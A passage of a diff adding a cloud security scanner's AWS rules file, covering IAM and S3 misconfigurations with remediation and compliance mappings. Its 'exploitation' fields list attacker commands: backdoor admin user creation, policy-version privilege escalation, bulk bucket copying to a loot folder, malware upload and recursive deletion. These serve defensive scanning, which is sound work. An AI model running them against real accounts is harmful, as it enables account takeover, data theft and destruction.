@@ -1,0 +1,2206 @@
+# CloudRift AWS Misconfiguration Rules
+# 114 rules covering IAM, S3, EC2, RDS, Lambda, CloudTrail, Network, EKS, KMS, Secrets, GuardDuty
+# References: CIS AWS Foundations Benchmark v1.5, MITRE ATT&CK Cloud Matrix, SOC2, PCI-DSS
+
+rules:
+  # ============================================================================
+  # IAM Rules (22)
+  # ============================================================================
+
+  - id: CR-AWS-IAM-001
+    title: "Root account access key exists"
+    severity: critical
+    service: iam
+    resource_type: account
+    description: "The AWS root account has active access keys. The root account has unrestricted access to all resources and services in the AWS account. Access keys provide programmatic access that cannot be restricted by IAM policies."
+    impact: "Compromise of root access keys grants complete control over the entire AWS account including billing, all services, and the ability to create/delete any resource. Root keys cannot be scoped with IAM policies and bypass all permission boundaries."
+    remediation: "Delete root account access keys via the AWS Management Console under Security Credentials. Use IAM users or roles with least-privilege policies for all programmatic access. Enable AWS Organizations SCPs as an additional guardrail."
+    exploitation: "aws sts get-caller-identity (verify root access). aws iam create-user --user-name backdoor. aws iam attach-user-policy --user-name backdoor --policy-arn arn:aws:iam::aws:policy/AdministratorAccess. aws iam create-access-key --user-name backdoor. Pacu module: iam__backdoor_users_keys. With root keys, attacker can disable CloudTrail, modify billing, close the account."
+    compliance:
+      - "CIS-AWS-1.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.1"
+      - "NIST-AC-6(5)"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_root-user.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/best-practices.html#lock-away-credentials"
+
+  - id: CR-AWS-IAM-002
+    title: "Root account without MFA"
+    severity: critical
+    service: iam
+    resource_type: account
+    description: "Multi-factor authentication (MFA) is not enabled on the AWS root account. The root account has unrestricted access to all resources and should be protected with the strongest authentication mechanisms available."
+    impact: "Without MFA, the root account is protected only by a password. If the password is compromised through phishing, credential stuffing, or data breach, an attacker gains full unrestricted access to the entire AWS account."
+    remediation: "Enable hardware MFA (FIDO2 security key preferred) on the root account via IAM console > Security Credentials > MFA. Store the MFA device securely in a physical safe. Consider enabling a virtual MFA as backup."
+    exploitation: "If password is obtained via phishing or credential stuffing: Sign in at https://console.aws.amazon.com as root. Full account takeover possible. aws iam create-user, aws organizations leave-organization. Attacker can disable all security controls, delete CloudTrail logs, modify billing."
+    compliance:
+      - "CIS-AWS-1.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+      - "NIST-IA-2(1)"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_root-user.html#id_root-user_manage_mfa"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_mfa.html"
+
+  - id: CR-AWS-IAM-003
+    title: "IAM user without MFA"
+    severity: high
+    service: iam
+    resource_type: user
+    description: "An IAM user with console access does not have MFA enabled. MFA adds a second layer of authentication beyond just a password, significantly reducing the risk of unauthorized access from compromised credentials."
+    impact: "Users without MFA are vulnerable to credential-based attacks including phishing, password spraying, and credential stuffing. A compromised user account provides an attacker with whatever permissions are assigned to that user."
+    remediation: "Enable MFA for all IAM users with console access. Use virtual MFA apps (Authy, Google Authenticator) or hardware tokens. Enforce MFA via IAM policy conditions (aws:MultiFactorAuthPresent). Consider using AWS SSO with organizational MFA requirements."
+    exploitation: "Password spray attack against AWS console login. aws iam list-users to enumerate targets. If password obtained: sign in and enumerate permissions. aws sts get-caller-identity, then aws iam list-attached-user-policies --user-name TARGET. Pacu module: iam__enum_permissions."
+    compliance:
+      - "CIS-AWS-1.10"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+      - "NIST-IA-2(1)"
+    mitre_attack:
+      - "T1078.004"
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_mfa.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_mfa_enable.html"
+
+  - id: CR-AWS-IAM-004
+    title: "Access key older than 90 days"
+    severity: high
+    service: iam
+    resource_type: access_key
+    description: "An IAM user has an access key that has not been rotated in over 90 days. Long-lived access keys increase the window of opportunity for an attacker to use compromised credentials."
+    impact: "Stale access keys have a higher probability of being exposed through code repositories, configuration files, logs, or developer workstations. Longer key lifetimes mean compromised keys remain valid for extended periods."
+    remediation: "Rotate access keys every 90 days or less. Use aws iam create-access-key to create new key, update applications, then aws iam delete-access-key to remove old key. Prefer IAM roles with temporary credentials over long-lived access keys."
+    exploitation: "Search for exposed keys: trufflehog, gitleaks against repos. Check ~/.aws/credentials on compromised hosts. aws sts get-caller-identity --access-key AKIA... Pacu module: iam__enum_permissions. Use discovered keys for lateral movement across AWS services."
+    compliance:
+      - "CIS-AWS-1.14"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+      - "NIST-AC-2(3)"
+    mitre_attack:
+      - "T1078.004"
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_access-keys.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/best-practices.html#rotate-credentials"
+
+  - id: CR-AWS-IAM-005
+    title: "Access key not rotated"
+    severity: medium
+    service: iam
+    resource_type: access_key
+    description: "An IAM user access key has never been rotated since creation. Keys that are never rotated pose an increasing risk over time as the probability of exposure grows."
+    impact: "Non-rotated keys accumulate exposure risk. Keys may have been committed to source control, shared in messages, or stored insecurely during their extended lifetime without the organization's knowledge."
+    remediation: "Implement automated key rotation using AWS Config rules and Lambda functions. Establish a key rotation policy with maximum 90-day lifetime. Use AWS Secrets Manager for automatic rotation of keys used by applications."
+    exploitation: "Enumerate key age: aws iam list-access-keys --user-name USER. Cross-reference with git history: git log --all -p | grep AKIA. Check CI/CD environment variables. Keys found in older commits may still be active if never rotated."
+    compliance:
+      - "CIS-AWS-1.14"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+    mitre_attack:
+      - "T1078.004"
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_access-keys.html"
+      - "https://aws.amazon.com/blogs/security/how-to-rotate-access-keys-for-iam-users/"
+
+  - id: CR-AWS-IAM-006
+    title: "Unused IAM credentials older than 90 days"
+    severity: medium
+    service: iam
+    resource_type: user
+    description: "IAM user credentials (password or access keys) have not been used in over 90 days. Unused credentials indicate dormant accounts that increase the attack surface without providing business value."
+    impact: "Dormant accounts are prime targets for attackers as their compromise is less likely to be noticed. Former employees or contractors may retain access through forgotten credentials, creating insider threat risk."
+    remediation: "Generate an IAM credential report: aws iam generate-credential-report. Review and disable unused credentials. Implement automated detection using AWS Config rule iam-user-unused-credentials-check. Delete credentials unused for 90+ days."
+    exploitation: "aws iam generate-credential-report && aws iam get-credential-report to identify stale accounts. Target dormant accounts for password spraying as they likely have weaker passwords and less monitoring. Compromised dormant accounts may go undetected for months."
+    compliance:
+      - "CIS-AWS-1.12"
+      - "SOC2-CC6.2"
+      - "PCI-DSS-8.1.4"
+      - "NIST-AC-2(3)"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_finding-unused.html"
+      - "https://docs.aws.amazon.com/config/latest/developerguide/iam-user-unused-credentials-check.html"
+
+  - id: CR-AWS-IAM-007
+    title: "IAM policy with full admin access (*:*)"
+    severity: critical
+    service: iam
+    resource_type: policy
+    description: "An IAM policy grants Action: * on Resource: *, providing unrestricted administrative access to all AWS services and resources. This violates the principle of least privilege."
+    impact: "Any principal with this policy has god-mode access to the entire AWS account. Compromise of such a principal enables complete account takeover including data exfiltration, resource destruction, cryptomining, and backdoor creation."
+    remediation: "Replace wildcard policies with specific, scoped permissions. Use AWS Access Analyzer to generate least-privilege policies based on actual usage. Implement permission boundaries to cap maximum permissions. Use AWS managed policies as starting points."
+    exploitation: "aws iam list-policies --scope Local | grep AdministratorAccess. aws iam list-entities-for-policy --policy-arn POLICY_ARN. If compromised: aws iam create-user --user-name backdoor, aws iam attach-user-policy (persist access). Pacu modules: iam__backdoor_users_keys, iam__backdoor_users_password."
+    compliance:
+      - "CIS-AWS-1.16"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+      - "NIST-AC-6"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/best-practices.html#grant-least-privilege"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/access_policies_job-functions.html"
+
+  - id: CR-AWS-IAM-008
+    title: "IAM user with inline policy"
+    severity: medium
+    service: iam
+    resource_type: user
+    description: "An IAM user has an inline policy directly attached rather than using managed policies through groups. Inline policies are harder to audit, reuse, and manage at scale."
+    impact: "Inline policies complicate security auditing and may contain overly permissive rules that go unnoticed. They cannot be versioned, reused, or centrally managed, leading to policy sprawl and inconsistent access controls."
+    remediation: "Convert inline policies to managed policies. Attach managed policies to IAM groups rather than individual users. Use aws iam list-user-policies to identify inline policies. Migrate to AWS IAM Identity Center for centralized access management."
+    exploitation: "aws iam list-user-policies --user-name USER (enumerate inline policies). aws iam get-user-policy --user-name USER --policy-name POLICY (read policy). Inline policies may contain overly broad permissions that were quick fixes and never cleaned up."
+    compliance:
+      - "CIS-AWS-1.15"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/access_policies_managed-vs-inline.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/best-practices.html#use-groups-for-permissions"
+
+  - id: CR-AWS-IAM-009
+    title: "IAM policy allows privilege escalation"
+    severity: critical
+    service: iam
+    resource_type: policy
+    description: "An IAM policy contains permissions that can be chained to escalate privileges. Dangerous permission combinations include iam:CreatePolicyVersion, iam:SetDefaultPolicyVersion, iam:PassRole with lambda:CreateFunction, iam:AttachUserPolicy, iam:AttachGroupPolicy, iam:PutUserPolicy, iam:PutGroupPolicy, iam:AddUserToGroup, sts:AssumeRole, or iam:CreateLoginProfile."
+    impact: "An attacker with these permissions can escalate from limited access to full administrative control. At least 21 known privilege escalation paths exist in AWS IAM, allowing low-privilege users to grant themselves unrestricted access."
+    remediation: "Audit all IAM policies for privilege escalation paths using tools like PMapper, Cloudsplaining, or AWS Access Analyzer. Remove or restrict dangerous permission combinations. Implement permission boundaries on all IAM entities. Use SCPs to prevent privilege escalation actions."
+    exploitation: "Pacu module: iam__privesc_scan. PMapper: pmapper graph create && pmapper query 'who can do iam:* on *'. Escalation via CreatePolicyVersion: aws iam create-policy-version --policy-arn ARN --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}' --set-as-default. Via PassRole+Lambda: aws lambda create-function with admin role, then invoke."
+    compliance:
+      - "CIS-AWS-1.16"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+      - "NIST-AC-6(5)"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+      - "T1484"
+    references:
+      - "https://rhinosecuritylabs.com/aws/aws-privilege-escalation-methods-mitigation/"
+      - "https://bishopfox.com/blog/privilege-escalation-in-aws"
+      - "https://github.com/RhinoSecurityLabs/pacu"
+
+  - id: CR-AWS-IAM-010
+    title: "Cross-account role trust too permissive"
+    severity: high
+    service: iam
+    resource_type: role
+    description: "An IAM role trust policy allows assumption from an overly broad set of AWS accounts, possibly using wildcards or missing ExternalId conditions. This enables unauthorized cross-account access."
+    impact: "Overly permissive trust policies can allow any entity in a trusted account to assume the role. Without ExternalId, the role is vulnerable to confused deputy attacks where a third-party service is tricked into assuming the role."
+    remediation: "Restrict trust policies to specific IAM principals (roles/users) rather than entire accounts. Always include the aws:SourceAccount or sts:ExternalId conditions. Use aws:PrincipalOrgID to restrict to your AWS Organization. Regularly audit trust relationships."
+    exploitation: "aws iam list-roles | jq '.Roles[].AssumeRolePolicyDocument' (enumerate trusts). If your account is trusted: aws sts assume-role --role-arn arn:aws:iam::TARGET:role/ROLE --role-session-name attack. Confused deputy: trick a trusted service into calling sts:AssumeRole on your behalf."
+    compliance:
+      - "CIS-AWS-1.16"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+      - "T1537"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_roles_create_for-user_externalid.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/confused-deputy.html"
+
+  - id: CR-AWS-IAM-011
+    title: "Password policy does not require uppercase characters"
+    severity: medium
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy does not require at least one uppercase letter. This reduces password complexity and makes passwords more susceptible to brute-force attacks."
+    impact: "Weaker password policies increase the success rate of password guessing and brute-force attacks against IAM user console passwords. Reduced character set requirements make dictionary attacks more effective."
+    remediation: "Update the password policy: aws iam update-account-password-policy --require-uppercase-characters. Ensure the policy is comprehensive with all complexity requirements enabled."
+    exploitation: "aws iam get-account-password-policy (check policy). Weak policies enable password spraying: use common passwords without uppercase (password123, welcome1). Tools: Spraying Toolkit for AWS console login brute force."
+    compliance:
+      - "CIS-AWS-1.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.3"
+      - "NIST-IA-5(1)"
+    mitre_attack:
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+
+  - id: CR-AWS-IAM-012
+    title: "Password policy does not require lowercase characters"
+    severity: medium
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy does not require at least one lowercase letter. This reduces the effective character set for passwords."
+    impact: "Reduced password complexity requirements make IAM user passwords more susceptible to brute-force and dictionary attacks. Passwords using only uppercase or numbers have a significantly smaller keyspace."
+    remediation: "Update the password policy: aws iam update-account-password-policy --require-lowercase-characters. Apply all CIS-recommended password complexity requirements simultaneously."
+    exploitation: "aws iam get-account-password-policy. Identify weak policy, then target with password spray using simple all-caps or numeric passwords. Reduced complexity = faster brute force."
+    compliance:
+      - "CIS-AWS-1.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.3"
+      - "NIST-IA-5(1)"
+    mitre_attack:
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+
+  - id: CR-AWS-IAM-013
+    title: "Password policy does not require numbers"
+    severity: medium
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy does not require at least one numeric character. This reduces password entropy and complexity."
+    impact: "Without numeric requirements, users may choose purely alphabetic passwords that are more susceptible to dictionary-based attacks and common password lists."
+    remediation: "Update the password policy: aws iam update-account-password-policy --require-numbers. Combine with all other complexity requirements for defense in depth."
+    exploitation: "aws iam get-account-password-policy. Use rockyou.txt or similar wordlists filtered for alpha-only passwords. AWS console login does not have account lockout by default, enabling sustained password spray."
+    compliance:
+      - "CIS-AWS-1.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.3"
+      - "NIST-IA-5(1)"
+    mitre_attack:
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+
+  - id: CR-AWS-IAM-014
+    title: "Password policy does not require symbols"
+    severity: medium
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy does not require at least one special character (symbol). Special characters significantly increase the keyspace for brute-force attacks."
+    impact: "Passwords without special characters have a reduced keyspace, making brute-force attacks faster. Many common passwords in breach databases lack special characters."
+    remediation: "Update the password policy: aws iam update-account-password-policy --require-symbols. Ensure all four character type requirements are enabled (uppercase, lowercase, numbers, symbols)."
+    exploitation: "aws iam get-account-password-policy. No symbol requirement enables attacks with alphanumeric-only wordlists. Hashcat rule-based attacks are more effective with reduced charset requirements."
+    compliance:
+      - "CIS-AWS-1.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.3"
+      - "NIST-IA-5(1)"
+    mitre_attack:
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+
+  - id: CR-AWS-IAM-015
+    title: "Password policy minimum length less than 14 characters"
+    severity: medium
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy requires fewer than 14 characters. CIS recommends a minimum of 14 characters to provide adequate protection against brute-force attacks."
+    impact: "Short passwords are exponentially easier to brute-force. Each additional character multiplies the keyspace. Passwords under 14 characters can potentially be cracked with modern GPU-based attacks."
+    remediation: "Update the password policy: aws iam update-account-password-policy --minimum-password-length 14. Consider recommending passphrases of 20+ characters for privileged accounts."
+    exploitation: "aws iam get-account-password-policy. Short minimum length allows users to set weak passwords. hashcat with cloud GPU instances can crack 8-char passwords in hours. 14+ chars significantly increases time-to-crack."
+    compliance:
+      - "CIS-AWS-1.9"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.3"
+      - "NIST-IA-5(1)"
+    mitre_attack:
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+      - "https://pages.nist.gov/800-63-3/sp800-63b.html"
+
+  - id: CR-AWS-IAM-016
+    title: "Password policy has no expiration"
+    severity: low
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy does not enforce password expiration. While NIST 800-63B recommends against arbitrary rotation, AWS CIS still recommends a maximum age of 90 days for environments not using MFA universally."
+    impact: "Without password expiration, compromised passwords remain valid indefinitely. In environments where MFA is not enforced for all users, password rotation provides an additional layer of defense."
+    remediation: "Set password expiration: aws iam update-account-password-policy --max-password-age 90. Prioritize MFA enforcement over password rotation. If all users have MFA, password expiration can be relaxed per NIST guidance."
+    exploitation: "aws iam get-account-password-policy. Non-expiring passwords mean compromised credentials remain valid until manually changed. Credential stuffing from breached databases can succeed months or years after the breach."
+    compliance:
+      - "CIS-AWS-1.11"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+
+  - id: CR-AWS-IAM-017
+    title: "Password policy does not prevent password reuse"
+    severity: low
+    service: iam
+    resource_type: account
+    description: "The IAM account password policy does not prevent reuse of previous passwords. Users may cycle back to previously used passwords, negating the benefits of password rotation."
+    impact: "Without password reuse prevention, users can alternate between a small set of passwords. If a previous password was compromised, the user may inadvertently return to it, re-exposing their account."
+    remediation: "Set password reuse prevention: aws iam update-account-password-policy --password-reuse-prevention 24. This prevents reuse of the last 24 passwords."
+    exploitation: "aws iam get-account-password-policy. If password reuse is allowed, previously compromised passwords may be reused by the user. Try known previous passwords from credential breach databases."
+    compliance:
+      - "CIS-AWS-1.12"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.5"
+    mitre_attack:
+      - "T1078.004"
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_account-policy.html"
+
+  - id: CR-AWS-IAM-018
+    title: "Multiple active access keys for a single user"
+    severity: medium
+    service: iam
+    resource_type: access_key
+    description: "An IAM user has more than one active access key. Each user should have at most one active access key. Multiple keys increase the attack surface and complicate key management."
+    impact: "Multiple active keys increase the probability that at least one key is exposed. The secondary key may have been created for testing and forgotten, left in insecure locations, or shared with unauthorized parties."
+    remediation: "Review access key usage: aws iam get-access-key-last-used --access-key-id KEYID. Deactivate unused keys: aws iam update-access-key --access-key-id KEYID --status Inactive. Delete confirmed unused keys after a monitoring period."
+    exploitation: "aws iam list-access-keys --user-name USER. Multiple keys suggest poor key hygiene. The second key may be in a less secure location (dev laptop, shared repo, CI/CD config). Search for both keys across the attack surface."
+    compliance:
+      - "CIS-AWS-1.13"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2"
+    mitre_attack:
+      - "T1078.004"
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_access-keys.html"
+
+  - id: CR-AWS-IAM-019
+    title: "IAM user with both console and programmatic access"
+    severity: low
+    service: iam
+    resource_type: user
+    description: "An IAM user has both console password and active access keys, providing two separate authentication methods. This increases the attack surface and complicates credential management."
+    impact: "Users with dual access methods present two distinct attack vectors. Console access is vulnerable to phishing while access keys are vulnerable to code/config exposure. Compromise of either grants the same permissions."
+    remediation: "Determine if the user needs both access types. Remove console access for service accounts and programmatic-only users. Remove access keys for console-only users. Use IAM roles for programmatic access from EC2/Lambda."
+    exploitation: "aws iam list-users, then for each: aws iam get-login-profile and aws iam list-access-keys. Users with both are higher-value targets. Try password spray against console while also searching for exposed keys."
+    compliance:
+      - "CIS-AWS-1.13"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords.html"
+
+  - id: CR-AWS-IAM-020
+    title: "IAM group with no members"
+    severity: info
+    service: iam
+    resource_type: group
+    description: "An IAM group exists with no members. Empty groups may indicate abandoned access patterns or incomplete cleanup of deprovisioned users."
+    impact: "Empty groups with attached policies represent dormant permission sets. If a user is later added to the group inadvertently, they inherit potentially inappropriate permissions. Stale groups clutter IAM configuration."
+    remediation: "Review empty groups: aws iam get-group --group-name GROUP. Delete groups that are no longer needed: aws iam delete-group. Document active groups and their intended purpose."
+    exploitation: "aws iam list-groups, then aws iam get-group for each. Empty groups with powerful policies are interesting - an attacker who can add users to groups (iam:AddUserToGroup) can self-assign these permissions."
+    compliance:
+      - "SOC2-CC6.3"
+      - "NIST-AC-2"
+    mitre_attack:
+      - "T1098"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_groups.html"
+
+  - id: CR-AWS-IAM-021
+    title: "Wildcard resource in IAM policy"
+    severity: high
+    service: iam
+    resource_type: policy
+    description: "An IAM policy uses Resource: * (wildcard) for sensitive actions. While some read-only actions require wildcard resources, write and administrative actions should be scoped to specific resource ARNs."
+    impact: "Wildcard resources allow the associated actions on all resources in the account. Combined with dangerous actions like s3:DeleteBucket, ec2:TerminateInstances, or iam:CreateUser, this grants excessive blast radius."
+    remediation: "Scope Resource fields to specific ARNs or ARN patterns. Use AWS Access Analyzer to identify unused permissions and generate scoped policies. Apply resource-level restrictions for all write operations."
+    exploitation: "aws iam get-policy-version --policy-arn ARN --version-id VER. Identify policies with Resource:* and dangerous actions. If compromised user has s3:* on Resource:*, enumerate all buckets: aws s3 ls, then exfiltrate: aws s3 sync s3://bucket /tmp/loot."
+    compliance:
+      - "CIS-AWS-1.16"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+      - "NIST-AC-6"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/access_policies.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/best-practices.html#grant-least-privilege"
+
+  - id: CR-AWS-IAM-022
+    title: "IAM role with overly permissive trust relationship"
+    severity: high
+    service: iam
+    resource_type: role
+    description: "An IAM role trust policy uses overly broad principal specifications such as AWS: * or allows assumption from any entity in a large number of accounts without conditions."
+    impact: "An overly permissive trust relationship may allow any AWS entity to assume the role. Principal: * combined with no conditions allows any AWS account in the world to assume the role, granting its permissions to unknown attackers."
+    remediation: "Restrict trust policies to specific principals (arn:aws:iam::ACCOUNT:role/SPECIFIC-ROLE). Add conditions such as sts:ExternalId, aws:SourceArn, or aws:PrincipalOrgID. Never use Principal: * without restrictive conditions."
+    exploitation: "aws iam list-roles | jq '.Roles[] | select(.AssumeRolePolicyDocument.Statement[].Principal == \"*\")'. From attacker account: aws sts assume-role --role-arn arn:aws:iam::TARGET:role/MISCONFIGURED-ROLE --role-session-name attack. Enumerate and pivot through discovered permissions."
+    compliance:
+      - "CIS-AWS-1.16"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/id_roles_create_for-user.html"
+      - "https://docs.aws.amazon.com/IAM/latest/UserGuide/reference_policies_elements_principal.html"
+
+  # ============================================================================
+  # S3 Rules (16)
+  # ============================================================================
+
+  - id: CR-AWS-S3-001
+    title: "S3 bucket allows public access"
+    severity: critical
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket is configured to allow public access through a combination of ACLs, bucket policy, or missing Block Public Access settings. Any anonymous user on the internet can access the bucket's contents."
+    impact: "Public S3 buckets have been responsible for some of the largest data breaches in history. Sensitive data including PII, credentials, backups, and intellectual property can be accessed by anyone. Automated scanners continuously search for public buckets."
+    remediation: "Enable S3 Block Public Access at the account level: aws s3control put-public-access-block --account-id ACCT --public-access-block-configuration BlockPublicAcls=true,IgnorePublicAcls=true,BlockPublicPolicy=true,RestrictPublicBuckets=true. Review and remove public ACLs and bucket policies."
+    exploitation: "aws s3 ls s3://bucket-name --no-sign-request. aws s3 sync s3://bucket-name /tmp/loot --no-sign-request. Tools: bucket_finder, AWSBucketDump, lazys3. curl https://bucket-name.s3.amazonaws.com/ to list contents. Check for sensitive files: .env, credentials, backups, database dumps."
+    compliance:
+      - "CIS-AWS-2.1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+      - "NIST-AC-3"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/access-control-block-public-access.html"
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/security-best-practices.html"
+
+  - id: CR-AWS-S3-002
+    title: "S3 bucket ACL allows public read"
+    severity: critical
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket has an ACL that grants read access to the AllUsers or AuthenticatedUsers groups, making bucket contents readable by anyone on the internet or any AWS authenticated user."
+    impact: "All objects in the bucket can be listed and downloaded by anonymous users. This includes potentially sensitive data, configuration files, credentials, and intellectual property. The AllUsers grant makes data accessible to the entire internet."
+    remediation: "Remove public ACL grants: aws s3api put-bucket-acl --bucket BUCKET --acl private. Enable Block Public Access to prevent future public ACLs. Migrate to bucket policies for access control instead of ACLs."
+    exploitation: "aws s3api get-bucket-acl --bucket BUCKET --no-sign-request. If AllUsers has READ: aws s3 ls s3://BUCKET --no-sign-request, aws s3 cp s3://BUCKET/file /tmp/ --no-sign-request. Scan with: for bucket in $(cat buckets.txt); do aws s3 ls s3://$bucket --no-sign-request 2>/dev/null && echo PUBLIC: $bucket; done"
+    compliance:
+      - "CIS-AWS-2.1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/acl-overview.html"
+
+  - id: CR-AWS-S3-003
+    title: "S3 bucket ACL allows public write"
+    severity: critical
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket has an ACL granting write access to AllUsers or AuthenticatedUsers, allowing anyone to upload, modify, or delete objects in the bucket."
+    impact: "Public write access allows attackers to upload malicious content, modify existing files (supply chain attacks), delete data, or use the bucket for malware distribution. Writable buckets hosting static websites can be defaced or used to serve exploits."
+    remediation: "Remove public write ACL: aws s3api put-bucket-acl --bucket BUCKET --acl private. Enable S3 Block Public Access. Enable versioning to protect against object deletion. Enable MFA Delete for critical buckets."
+    exploitation: "aws s3api get-bucket-acl --bucket BUCKET --no-sign-request. If AllUsers has WRITE: aws s3 cp malware.js s3://BUCKET/assets/app.js --no-sign-request (supply chain attack). aws s3 rm s3://BUCKET --recursive --no-sign-request (data destruction). Upload web shell to hosting bucket."
+    compliance:
+      - "CIS-AWS-2.1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1485"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/acl-overview.html"
+
+  - id: CR-AWS-S3-004
+    title: "S3 bucket policy allows public access"
+    severity: critical
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket policy contains a statement with Principal: * or Principal: AWS: * without restrictive conditions, granting access to any entity on the internet."
+    impact: "Bucket policies with wildcard principals expose data to the public internet. Even with specific actions allowed, the combination with Principal: * can expose sensitive data, enable data modification, or allow unauthorized uploads."
+    remediation: "Review and restrict bucket policies: aws s3api get-bucket-policy --bucket BUCKET. Remove Principal: * statements or add restrictive conditions (aws:SourceVpce, aws:SourceIp, aws:PrincipalOrgID). Enable S3 Block Public Access to override public policies."
+    exploitation: "aws s3api get-bucket-policy --bucket BUCKET --no-sign-request. Analyze policy for Principal:* with allowed actions. curl 'https://BUCKET.s3.amazonaws.com/?list-type=2' for listing. If GetObject allowed: iterate and download all objects."
+    compliance:
+      - "CIS-AWS-2.1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/bucket-policies.html"
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/example-bucket-policies.html"
+
+  - id: CR-AWS-S3-005
+    title: "S3 bucket without server-side encryption"
+    severity: high
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket does not have default server-side encryption enabled. Objects stored without encryption are at rest in plaintext on AWS storage systems."
+    impact: "Unencrypted objects are vulnerable if the underlying storage is compromised or if AWS access controls are bypassed. Compliance frameworks require encryption at rest for sensitive data. Without default encryption, individual object uploads may also lack encryption."
